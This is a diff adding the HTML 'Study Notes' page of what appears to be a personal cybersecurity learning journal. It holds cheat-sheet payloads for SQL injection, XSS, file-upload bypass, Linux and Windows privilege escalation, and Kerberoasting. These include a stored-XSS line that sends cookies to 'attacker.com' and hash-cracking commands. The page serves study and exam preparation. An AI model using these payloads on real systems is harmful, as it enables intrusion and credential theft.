@@ -1,0 +1,559 @@
+<!DOCTYPE html>
+<html lang="en" class="scroll-smooth">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>STUDY_NOTES // CYBER_JOURNAL</title>
+
+    <!-- Fonts -->
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Chakra+Petch:wght@300;400;500;600;700&family=Share+Tech+Mono&display=swap" rel="stylesheet">
+    
+    <!-- Tailwind -->
+    <script src="https://cdn.tailwindcss.com"></script>
+    <script src="https://unpkg.com/lucide@latest"></script>
+
+    <script>
+        tailwind.config = {
+            theme: {
+                extend: {
+                    fontFamily: {
+                        display: ['Chakra Petch', 'sans-serif'],
+                        mono: ['Share Tech Mono', 'monospace'],
+                    },
+                    colors: {
+                        void: '#050505',
+                        panel: '#0a0a0a',
+                        surface: '#111111',
+                        chrome: '#e5e5e5',
+                        acid: '#ccff00',
+                        acidDim: 'rgba(204, 255, 0, 0.1)',
+                        signal: '#ff2a2a',
+                        signalDim: 'rgba(255, 42, 42, 0.1)',
+                        ice: '#00f0ff',
+                        iceDim: 'rgba(0, 240, 255, 0.1)',
+                    },
+                    backgroundImage: {
+                        'grid-pattern': "linear-gradient(to right, #222 1px, transparent 1px), linear-gradient(to bottom, #222 1px, transparent 1px)",
+                    },
+                }
+            }
+        }
+    </script>
+
+    <style>
+        body {
+            background-color: #050505;
+            color: #e5e5e5;
+            cursor: crosshair;
+        }
+
+        ::selection {
+            background-color: #ccff00;
+            color: #000;
+        }
+
+        ::-webkit-scrollbar { width: 6px; }
+        ::-webkit-scrollbar-track { background: #050505; }
+        ::-webkit-scrollbar-thumb { background: #333; }
+        ::-webkit-scrollbar-thumb:hover { background: #ccff00; }
+
+        .clip-notch {
+            clip-path: polygon(0 0, 100% 0, 100% calc(100% - 10px), calc(100% - 10px) 100%, 0 100%);
+        }
+
+        .accordion-content {
+            max-height: 0;
+            overflow: hidden;
+            transition: max-height 0.3s cubic-bezier(0, 1, 0, 1);
+        }
+        .accordion-item.active .accordion-content {
+            max-height: 2000px;
+            transition: max-height 0.5s ease-in-out;
+        }
+        .accordion-icon {
+            transition: transform 0.3s ease;
+        }
+        .accordion-item.active .accordion-icon {
+            transform: rotate(180deg);
+        }
+    </style>
+</head>
+<body class="antialiased font-mono">
+
+    <!-- Background Grid -->
+    <div class="fixed inset-0 bg-grid-pattern bg-[size:40px_40px] opacity-[0.07] pointer-events-none z-0"></div>
+
+    <div class="flex min-h-screen relative z-10">
+        
+        <!-- SIDEBAR -->
+        <aside class="w-64 fixed h-full border-r border-white/10 bg-void hidden md:flex flex-col z-50">
+            <div class="p-6 border-b border-white/10">
+                <a href="index.html" class="flex items-center gap-3">
+                    <div class="w-8 h-8 bg-acid text-black flex items-center justify-center font-bold font-display text-xl clip-notch">Σ</div>
+                    <div>
+                        <h1 class="font-display font-bold text-lg tracking-wider text-chrome">CYBER_JOURNAL</h1>
+                        <p class="text-xs text-gray-500 tracking-[0.2em]">BUILD // HACK // LOG</p>
+                    </div>
+                </a>
+            </div>
+
+            <nav class="flex-1 overflow-y-auto py-6 space-y-8 px-6">
+                
+                <div>
+                    <h3 class="text-xs font-bold text-acid mb-4 uppercase tracking-widest flex items-center gap-2">
+                        <i data-lucide="flag" class="w-3 h-3"></i> CTF Writeups
+                    </h3>
+                    <ul class="space-y-1 text-sm text-gray-500">
+                        <li><a href="index.html#tryhackme" class="block py-1 hover:text-chrome hover:pl-2 transition-all duration-200 border-l border-transparent hover:border-acid">TryHackMe</a></li>
+                        <li><a href="index.html#hackthebox" class="block py-1 hover:text-chrome hover:pl-2 transition-all duration-200 border-l border-transparent hover:border-acid">HackTheBox</a></li>
+                    </ul>
+                </div>
+
+                <div>
+                    <h3 class="text-xs font-bold text-ice mb-4 uppercase tracking-widest flex items-center gap-2">
+                        <i data-lucide="server" class="w-3 h-3"></i> Homelab
+                    </h3>
+                    <ul class="space-y-1 text-sm text-gray-500">
+                        <li><a href="homelab-infrastructure.html" class="block py-1 hover:text-chrome hover:pl-2 transition-all duration-200 border-l border-transparent hover:border-ice">Infrastructure</a></li>
+                        <li><a href="homelab-projects.html" class="block py-1 hover:text-chrome hover:pl-2 transition-all duration-200 border-l border-transparent hover:border-ice">Projects</a></li>
+                        <li><a href="homelab-automation.html" class="block py-1 hover:text-chrome hover:pl-2 transition-all duration-200 border-l border-transparent hover:border-ice">Automation</a></li>
+                    </ul>
+                </div>
+
+                <div>
+                    <h3 class="text-xs font-bold text-signal mb-4 uppercase tracking-widest flex items-center gap-2">
+                        <i data-lucide="book-open" class="w-3 h-3"></i> Learning
+                    </h3>
+                    <ul class="space-y-1 text-sm text-gray-500">
+                        <li><a href="study-notes.html" class="block py-1 text-chrome pl-2 border-l border-signal">Study Notes</a></li>
+                        <li><a href="tools-scripts.html" class="block py-1 hover:text-chrome hover:pl-2 transition-all duration-200 border-l border-transparent hover:border-signal">Tools & Scripts</a></li>
+                    </ul>
+                </div>
+
+            </nav>
+
+            <div class="p-6 border-t border-white/10 text-xs text-gray-600 font-mono">
+                LAST_UPDATE: <span class="text-acid">2026.01.19</span><br>
+                ENTRIES: <span class="text-ice">24</span>
+            </div>
+        </aside>
+
+        <!-- MAIN CONTENT -->
+        <main class="md:ml-64 flex-1 p-6 md:p-12 max-w-6xl mx-auto space-y-16">
+            
+            <!-- HEADER -->
+            <header class="border-b border-white/10 pb-8">
+                <h2 class="font-display text-4xl md:text-5xl text-signal mb-4">STUDY_NOTES</h2>
+                <p class="text-gray-400 text-lg font-mono border-l-2 border-signal pl-4">
+                    Security concepts, exam preparation, penetration testing methodologies, and vulnerability research notes.
+                </p>
+            </header>
+
+            <!-- CATEGORIES -->
+            <section>
+                <div class="grid grid-cols-2 md:grid-cols-4 gap-4 mb-12">
+                    <div class="bg-panel border border-white/10 p-4 text-center">
+                        <div class="text-2xl font-bold text-signal mb-1">12</div>
+                        <div class="text-xs text-gray-500">Web Exploitation</div>
+                    </div>
+                    <div class="bg-panel border border-white/10 p-4 text-center">
+                        <div class="text-2xl font-bold text-acid mb-1">8</div>
+                        <div class="text-xs text-gray-500">Privilege Escalation</div>
+                    </div>
+                    <div class="bg-panel border border-white/10 p-4 text-center">
+                        <div class="text-2xl font-bold text-ice mb-1">15</div>
+                        <div class="text-xs text-gray-500">Active Directory</div>
+                    </div>
+                    <div class="bg-panel border border-white/10 p-4 text-center">
+                        <div class="text-2xl font-bold text-chrome mb-1">6</div>
+                        <div class="text-xs text-gray-500">Reverse Engineering</div>
+                    </div>
+                </div>
+            </section>
+
+            <!-- WEB EXPLOITATION NOTES -->
+            <section>
+                <div class="flex items-end justify-between border-b border-white/10 pb-4 mb-8">
+                    <h3 class="font-display text-2xl text-signal">01 // WEB_EXPLOITATION</h3>
+                </div>
+
+                <div class="space-y-4">
+                    
+                    <!-- SQL Injection -->
+                    <div class="accordion-item border border-white/10 bg-panel">
+                        <button onclick="toggleAccordion(this)" class="w-full px-6 py-4 flex justify-between items-center bg-surface hover:bg-white/5 transition-colors">
+                            <div class="flex items-center gap-3">
+                                <div class="w-2 h-2 bg-signal rounded-full"></div>
+                                <span class="font-display text-lg text-chrome tracking-wide">SQL_INJECTION</span>
+                            </div>
+                            <i data-lucide="chevron-down" class="accordion-icon w-5 h-5 text-gray-500"></i>
+                        </button>
+                        <div class="accordion-content">
+                            <div class="p-6 border-t border-white/10 space-y-4 font-mono text-sm">
+                                <div>
+                                    <h4 class="text-acid mb-2 font-display">UNION-BASED INJECTION</h4>
+                                    <p class="text-gray-400 mb-3">Retrieve data from other database tables using UNION operator.</p>
+                                    <div class="bg-surface border border-white/10 p-4">
+                                        <code class="text-xs text-gray-300">
+                                            ' UNION SELECT NULL,username,password FROM users--<br>
+                                            ' UNION SELECT 1,2,group_concat(table_name) FROM information_schema.tables--
+                                        </code>
+                                    </div>
+                                </div>
+                                <div>
+                                    <h4 class="text-acid mb-2 font-display">BLIND SQLi</h4>
+                                    <p class="text-gray-400 mb-3">Extract data when application doesn't return database errors or data.</p>
+                                    <div class="bg-surface border border-white/10 p-4">
+                                        <code class="text-xs text-gray-300">
+                                            ' AND (SELECT SUBSTRING(password,1,1) FROM users WHERE username='admin')='a'--<br>
+                                            ' AND IF(1=1,SLEEP(5),0)--  (Time-based)
+                                        </code>
+                                    </div>
+                                </div>
+                                <div>
+                                    <h4 class="text-acid mb-2 font-display">TOOLS</h4>
+                                    <div class="flex gap-2">
+                                        <span class="text-xs bg-void border border-white/10 px-2 py-1 text-gray-500">sqlmap</span>
+                                        <span class="text-xs bg-void border border-white/10 px-2 py-1 text-gray-500">Burp Suite</span>
+                                        <span class="text-xs bg-void border border-white/10 px-2 py-1 text-gray-500">SQLNinja</span>
+                                    </div>
+                                </div>
+                            </div>
+                        </div>
+                    </div>
+
+                    <!-- XSS -->
+                    <div class="accordion-item border border-white/10 bg-panel">
+                        <button onclick="toggleAccordion(this)" class="w-full px-6 py-4 flex justify-between items-center bg-surface hover:bg-white/5 transition-colors">
+                            <div class="flex items-center gap-3">
+                                <div class="w-2 h-2 bg-signal rounded-full"></div>
+                                <span class="font-display text-lg text-chrome tracking-wide">CROSS-SITE_SCRIPTING</span>
+                            </div>
+                            <i data-lucide="chevron-down" class="accordion-icon w-5 h-5 text-gray-500"></i>
+                        </button>
+                        <div class="accordion-content">
+                            <div class="p-6 border-t border-white/10 space-y-4 font-mono text-sm">
+                                <div>
+                                    <h4 class="text-acid mb-2 font-display">REFLECTED XSS</h4>
+                                    <p class="text-gray-400 mb-3">Payload reflected in response immediately, requires user interaction.</p>
+                                    <div class="bg-surface border border-white/10 p-4">
+                                        <code class="text-xs text-gray-300">
+                                            &lt;script&gt;alert(document.cookie)&lt;/script&gt;<br>
+                                            &lt;img src=x onerror=alert('XSS')&gt;
+                                        </code>
+                                    </div>
+                                </div>
+                                <div>
+                                    <h4 class="text-acid mb-2 font-display">STORED XSS</h4>
+                                    <p class="text-gray-400 mb-3">Payload stored on server, triggers when data is displayed.</p>
+                                    <div class="bg-surface border border-white/10 p-4">
+                                        <code class="text-xs text-gray-300">
+                                            &lt;script&gt;fetch('http://attacker.com?c='+document.cookie)&lt;/script&gt;<br>
+                                            &lt;svg onload=alert(1)&gt;
+                                        </code>
+                                    </div>
+                                </div>
+                                <div>
+                                    <h4 class="text-acid mb-2 font-display">BYPASS TECHNIQUES</h4>
+                                    <ul class="text-gray-400 space-y-1">
+                                        <li class="flex items-start gap-2">
+                                            <span class="text-signal">></span>
+                                            Case variation: &lt;ScRiPt&gt;
+                                        </li>
+                                        <li class="flex items-start gap-2">
+                                            <span class="text-signal">></span>
+                                            Encoding: &amp;#60;script&amp;#62;
+                                        </li>
+                                        <li class="flex items-start gap-2">
+                                            <span class="text-signal">></span>
+                                            Alternative tags: &lt;svg&gt;, &lt;img&gt;, &lt;iframe&gt;
+                                        </li>
+                                    </ul>
+                                </div>
+                            </div>
+                        </div>
+                    </div>
+
+                    <!-- File Upload -->
+                    <div class="accordion-item border border-white/10 bg-panel">
+                        <button onclick="toggleAccordion(this)" class="w-full px-6 py-4 flex justify-between items-center bg-surface hover:bg-white/5 transition-colors">
+                            <div class="flex items-center gap-3">
+                                <div class="w-2 h-2 bg-signal rounded-full"></div>
+                                <span class="font-display text-lg text-chrome tracking-wide">FILE_UPLOAD_VULNERABILITIES</span>
+                            </div>
+                            <i data-lucide="chevron-down" class="accordion-icon w-5 h-5 text-gray-500"></i>
+                        </button>
+                        <div class="accordion-content">
+                            <div class="p-6 border-t border-white/10 space-y-4 font-mono text-sm">
+                                <div>
+                                    <h4 class="text-acid mb-2 font-display">BYPASS TECHNIQUES</h4>
+                                    <ul class="text-gray-400 space-y-2">
+                                        <li class="flex items-start gap-2">
+                                            <span class="text-signal">></span>
+                                            <div>
+                                                <div class="text-white">Double extensions:</div>
+                                                <code class="text-xs">shell.php.jpg, shell.php.png</code>
+                                            </div>
+                                        </li>
+                                        <li class="flex items-start gap-2">
+                                            <span class="text-signal">></span>
+                                            <div>
+                                                <div class="text-white">Null byte injection:</div>
+                                                <code class="text-xs">shell.php%00.jpg</code>
+                                            </div>
+                                        </li>
+                                        <li class="flex items-start gap-2">
+                                            <span class="text-signal">></span>
+                                            <div>
+                                                <div class="text-white">MIME type manipulation:</div>
+                                                <code class="text-xs">Change Content-Type to image/jpeg</code>
+                                            </div>
+                                        </li>
+                                        <li class="flex items-start gap-2">
+                                            <span class="text-signal">></span>
+                                            <div>
+                                                <div class="text-white">Magic bytes:</div>
+                                                <code class="text-xs">Add GIF89a header to PHP file</code>
+                                            </div>
+                                        </li>
+                                    </ul>
+                                </div>
+                            </div>
+                        </div>
+                    </div>
+
+                </div>
+            </section>
+
+            <!-- PRIVILEGE ESCALATION -->
+            <section>
+                <div class="flex items-end justify-between border-b border-white/10 pb-4 mb-8">
+                    <h3 class="font-display text-2xl text-acid">02 // PRIVILEGE_ESCALATION</h3>
+                </div>
+
+                <div class="space-y-4">
+                    
+                    <!-- Linux PrivEsc -->
+                    <div class="accordion-item border border-white/10 bg-panel">
+                        <button onclick="toggleAccordion(this)" class="w-full px-6 py-4 flex justify-between items-center bg-surface hover:bg-white/5 transition-colors">
+                            <div class="flex items-center gap-3">
+                                <div class="w-2 h-2 bg-acid rounded-full"></div>
+                                <span class="font-display text-lg text-chrome tracking-wide">LINUX_PRIVESC</span>
+                            </div>
+                            <i data-lucide="chevron-down" class="accordion-icon w-5 h-5 text-gray-500"></i>
+                        </button>
+                        <div class="accordion-content">
+                            <div class="p-6 border-t border-white/10 space-y-4 font-mono text-sm">
+                                <div>
+                                    <h4 class="text-acid mb-2 font-display">SUID BINARIES</h4>
+                                    <p class="text-gray-400 mb-3">Find SUID files that can be exploited:</p>
+                                    <div class="bg-surface border border-white/10 p-4">
+                                        <code class="text-xs text-gray-300">
+                                            find / -perm -u=s -type f 2>/dev/null<br>
+                                            find / -perm -4000 2>/dev/null
+                                        </code>
+                                    </div>
+                                </div>
+                                <div>
+                                    <h4 class="text-acid mb-2 font-display">SUDO MISCONFIGURATIONS</h4>
+                                    <div class="bg-surface border border-white/10 p-4">
+                                        <code class="text-xs text-gray-300">
+                                            sudo -l  # Check sudo permissions<br>
+                                            sudo -u#-1 /bin/bash  # CVE-2019-14287
+                                        </code>
+                                    </div>
+                                </div>
+                                <div>
+                                    <h4 class="text-acid mb-2 font-display">KERNEL EXPLOITS</h4>
+                                    <p class="text-gray-400 mb-2">Check kernel version and search for exploits:</p>
+                                    <div class="bg-surface border border-white/10 p-4">
+                                        <code class="text-xs text-gray-300">
+                                            uname -a<br>
+                                            searchsploit "Linux Kernel"
+                                        </code>
+                                    </div>
+                                </div>
+                                <div>
+                                    <h4 class="text-acid mb-2 font-display">ENUMERATION SCRIPTS</h4>
+                                    <div class="flex gap-2">
+                                        <span class="text-xs bg-void border border-white/10 px-2 py-1 text-gray-500">LinPEAS</span>
+                                        <span class="text-xs bg-void border border-white/10 px-2 py-1 text-gray-500">LinEnum</span>
+                                        <span class="text-xs bg-void border border-white/10 px-2 py-1 text-gray-500">pspy</span>
+                                    </div>
+                                </div>
+                            </div>
+                        </div>
+                    </div>
+
+                    <!-- Windows PrivEsc -->
+                    <div class="accordion-item border border-white/10 bg-panel">
+                        <button onclick="toggleAccordion(this)" class="w-full px-6 py-4 flex justify-between items-center bg-surface hover:bg-white/5 transition-colors">
+                            <div class="flex items-center gap-3">
+                                <div class="w-2 h-2 bg-acid rounded-full"></div>
+                                <span class="font-display text-lg text-chrome tracking-wide">WINDOWS_PRIVESC</span>
+                            </div>
+                            <i data-lucide="chevron-down" class="accordion-icon w-5 h-5 text-gray-500"></i>
+                        </button>
+                        <div class="accordion-content">
+                            <div class="p-6 border-t border-white/10 space-y-4 font-mono text-sm">
+                                <div>
+                                    <h4 class="text-acid mb-2 font-display">UNQUOTED SERVICE PATHS</h4>
+                                    <div class="bg-surface border border-white/10 p-4">
+                                        <code class="text-xs text-gray-300">
+                                            wmic service get name,pathname,displayname,startmode | findstr /i auto | findstr /i /v "C:\Windows\\"
+                                        </code>
+                                    </div>
+                                </div>
+                                <div>
+                                    <h4 class="text-acid mb-2 font-display">TOKEN IMPERSONATION</h4>
+                                    <p class="text-gray-400 mb-2">SeImpersonatePrivilege exploitation:</p>
+                                    <div class="flex gap-2">
+                                        <span class="text-xs bg-void border border-white/10 px-2 py-1 text-gray-500">JuicyPotato</span>
+                                        <span class="text-xs bg-void border border-white/10 px-2 py-1 text-gray-500">PrintSpoofer</span>
+                                        <span class="text-xs bg-void border border-white/10 px-2 py-1 text-gray-500">RoguePotato</span>
+                                    </div>
+                                </div>
+                                <div>
+                                    <h4 class="text-acid mb-2 font-display">ENUMERATION</h4>
+                                    <div class="flex gap-2">
+                                        <span class="text-xs bg-void border border-white/10 px-2 py-1 text-gray-500">WinPEAS</span>
+                                        <span class="text-xs bg-void border border-white/10 px-2 py-1 text-gray-500">PowerUp</span>
+                                        <span class="text-xs bg-void border border-white/10 px-2 py-1 text-gray-500">Seatbelt</span>
+                                    </div>
+                                </div>
+                            </div>
+                        </div>
+                    </div>
+
+                </div>
+            </section>
+
+            <!-- ACTIVE DIRECTORY -->
+            <section class="pb-16">
+                <div class="flex items-end justify-between border-b border-white/10 pb-4 mb-8">
+                    <h3 class="font-display text-2xl text-ice">03 // ACTIVE_DIRECTORY</h3>
+                </div>
+
+                <div class="space-y-4">
+                    
+                    <!-- Kerberoasting -->
+                    <div class="accordion-item border border-white/10 bg-panel">
+                        <button onclick="toggleAccordion(this)" class="w-full px-6 py-4 flex justify-between items-center bg-surface hover:bg-white/5 transition-colors">
+                            <div class="flex items-center gap-3">
+                                <div class="w-2 h-2 bg-ice rounded-full"></div>
+                                <span class="font-display text-lg text-chrome tracking-wide">KERBEROASTING</span>
+                            </div>
+                            <i data-lucide="chevron-down" class="accordion-icon w-5 h-5 text-gray-500"></i>
+                        </button>
+                        <div class="accordion-content">
+                            <div class="p-6 border-t border-white/10 space-y-4 font-mono text-sm">
+                                <div>
+                                    <p class="text-gray-400 mb-3">Request service tickets for accounts with SPNs, crack offline.</p>
+                                    <div class="bg-surface border border-white/10 p-4 mb-3">
+                                        <code class="text-xs text-gray-300">
+                                            # Request tickets<br>
+                                            GetUserSPNs.py domain/user:password -dc-ip 10.10.10.10 -request<br><br>
+                                            # Crack with hashcat<br>
+                                            hashcat -m 13100 hash.txt /usr/share/wordlists/rockyou.txt
+                                        </code>
+                                    </div>
+                                    <div>
+                                        <h4 class="text-acid mb-2">TOOLS</h4>
+                                        <div class="flex gap-2">
+                                            <span class="text-xs bg-void border border-white/10 px-2 py-1 text-gray-500">Rubeus</span>
+                                            <span class="text-xs bg-void border border-white/10 px-2 py-1 text-gray-500">Impacket</span>
+                                            <span class="text-xs bg-void border border-white/10 px-2 py-1 text-gray-500">hashcat</span>
+                                        </div>
+                                    </div>
+                                </div>
+                            </div>
+                        </div>
+                    </div>
+
+                    <!-- AS-REP Roasting -->
+                    <div class="accordion-item border border-white/10 bg-panel">
+                        <button onclick="toggleAccordion(this)" class="w-full px-6 py-4 flex justify-between items-center bg-surface hover:bg-white/5 transition-colors">
+                            <div class="flex items-center gap-3">
+                                <div class="w-2 h-2 bg-ice rounded-full"></div>
+                                <span class="font-display text-lg text-chrome tracking-wide">AS-REP_ROASTING</span>
+                            </div>
+                            <i data-lucide="chevron-down" class="accordion-icon w-5 h-5 text-gray-500"></i>
+                        </button>
+                        <div class="accordion-content">
+                            <div class="p-6 border-t border-white/10 space-y-4 font-mono text-sm">
+                                <div>
+                                    <p class="text-gray-400 mb-3">Target accounts with "Do not require Kerberos preauthentication" enabled.</p>
+                                    <div class="bg-surface border border-white/10 p-4">
+                                        <code class="text-xs text-gray-300">
+                                            GetNPUsers.py domain/ -usersfile users.txt -dc-ip 10.10.10.10<br>
+                                            hashcat -m 18200 hash.txt /usr/share/wordlists/rockyou.txt
+                                        </code>
+                                    </div>
+                                </div>
+                            </div>
+                        </div>
+                    </div>
+
+                    <!-- BloodHound -->
+                    <div class="accordion-item border border-white/10 bg-panel">
+                        <button onclick="toggleAccordion(this)" class="w-full px-6 py-4 flex justify-between items-center bg-surface hover:bg-white/5 transition-colors">
+                            <div class="flex items-center gap-3">
+                                <div class="w-2 h-2 bg-ice rounded-full"></div>
+                                <span class="font-display text-lg text-chrome tracking-wide">BLOODHOUND_ENUMERATION</span>
+                            </div>
+                            <i data-lucide="chevron-down" class="accordion-icon w-5 h-5 text-gray-500"></i>
+                        </button>
+                        <div class="accordion-content">
+                            <div class="p-6 border-t border-white/10 space-y-4 font-mono text-sm">
+                                <div>
+                                    <h4 class="text-acid mb-2 font-display">COLLECTION</h4>
+                                    <div class="bg-surface border border-white/10 p-4 mb-3">
+                                        <code class="text-xs text-gray-300">
+                                            # SharpHound (from Windows)<br>
+                                            SharpHound.exe -c All<br><br>
+                                            # BloodHound.py (from Linux)<br>
+                                            bloodhound-python -u user -p password -d domain.local -dc dc.domain.local -c All
+                                        </code>
+                                    </div>
+                                    <h4 class="text-acid mb-2 font-display">USEFUL QUERIES</h4>
+                                    <ul class="text-gray-400 space-y-1">
+                                        <li class="flex items-start gap-2">
+                                            <span class="text-ice">></span>
+                                            Find shortest path to Domain Admins
+                                        </li>
+                                        <li class="flex items-start gap-2">
+                                            <span class="text-ice">></span>
+                                            Find Kerberoastable accounts
+                                        </li>
+                                        <li class="flex items-start gap-2">
+                                            <span class="text-ice">></span>
+                                            Find AS-REP Roastable accounts
+                                        </li>
+                                        <li class="flex items-start gap-2">
+                                            <span class="text-ice">></span>
+                                            Find computers with unconstrained delegation
+                                        </li>
+                                    </ul>
+                                </div>
+                            </div>
+                        </div>
+                    </div>
+
+                </div>
+            </section>
+
+        </main>
+    </div>
+
+    <script>
+        lucide.createIcons();
+
+        function toggleAccordion(button) {
+            const item = button.parentElement;
+            item.classList.toggle('active');
+        }
+    </script>
+</body>
+</html>
